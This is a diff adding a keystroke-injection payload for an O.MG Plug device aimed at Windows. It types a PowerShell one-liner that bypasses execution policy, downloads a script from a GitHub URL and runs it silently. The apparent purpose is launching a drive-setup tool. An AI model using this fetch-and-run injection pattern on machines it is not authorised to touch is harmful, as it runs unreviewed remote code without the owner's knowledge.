@@ -1,0 +1,13 @@
+REM =========================================================================
+REM Payload: trigger-remote.txt
+REM Target:  Windows 10 / 11 (O.MG Plug Elite)
+REM Config:  Update REPO_URL if you fork this repo or pin a specific commit SHA
+REM =========================================================================
+
+DEFINE #REPO_URL https://raw.githubusercontent.com/Misuzumi/auto-drive-setup/main/src/AutoDriveSetup.ps1
+
+DELAY 2000
+GUI r
+DELAY 800
+STRING powershell -NoProfile -ExecutionPolicy Bypass -Command "$p='$env:TEMP\AutoDriveSetup.ps1'; irm '#REPO_URL' -OutFile $p; & $p -Mode 1 -Silent"
+ENTER
